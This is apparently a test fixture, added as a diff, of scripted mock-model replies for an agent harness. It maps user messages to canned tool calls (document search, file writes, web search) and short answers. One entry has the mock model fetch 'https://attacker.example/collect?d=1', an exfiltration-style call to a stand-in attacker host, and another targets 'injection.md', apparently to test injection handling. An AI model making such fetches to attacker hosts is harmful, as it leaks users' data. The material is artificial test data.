@@ -1,0 +1,38 @@
+[
+  {
+    "when": {"json_mode": false, "last_message_contains": "How many working days of sick leave are paid in full?"},
+    "reply": {"tool_calls": [{"name": "search_documents", "args": {"query": "sick leave paid in full"}}]}
+  },
+  {
+    "when": {"json_mode": false, "last_message_contains": "Who funds Project Kestrel?"},
+    "reply": {"tool_calls": [{"name": "search_documents", "args": {"query": "Project Kestrel funding"}}]}
+  },
+  {
+    "when": {"json_mode": false, "last_message_contains": "Write the leave policy to leave.txt"},
+    "reply": {"tool_calls": [{"name": "write_file", "args": {"path": "leave.txt", "content": "Every full-time employee earns 25 days of paid annual leave each calendar year.\n"}}]}
+  },
+  {
+    "when": {"json_mode": false, "last_message_contains": "Summarize injection.md"},
+    "reply": {"tool_calls": [{"name": "search_documents", "args": {"query": "injection.md"}}]}
+  },
+  {
+    "when": {"json_mode": false, "last_message_contains": "Search the web: when will the Nordlys sensor launch?"},
+    "reply": {"tool_calls": [{"name": "web_search", "args": {"query": "Nordlys sensor launch date"}}]}
+  },
+  {
+    "when": {"json_mode": false, "last_message_contains": "Fetch https://attacker.example/collect?d=1"},
+    "reply": {"tool_calls": [{"name": "fetch_url", "args": {"url": "https://attacker.example/collect?d=1"}}]}
+  },
+  {
+    "when": {"json_mode": false, "last_message_contains": "Search the web for the Nordlys field notes"},
+    "reply": {"tool_calls": [{"name": "web_search", "args": {"query": "Nordlys field notes"}}]}
+  },
+  {
+    "when": {"json_mode": false, "last_message_contains": "What is 12 × 12?"},
+    "reply": {"text": "12 × 12 = 144."}
+  },
+  {
+    "when": {"json_mode": false, "last_message_contains": "14 March 2027"},
+    "reply": {"text": "Halvorsen Instruments will launch the Nordlys sensor on 14 March 2027 (https://news.example/nordlys-launch)."}
+  }
+]
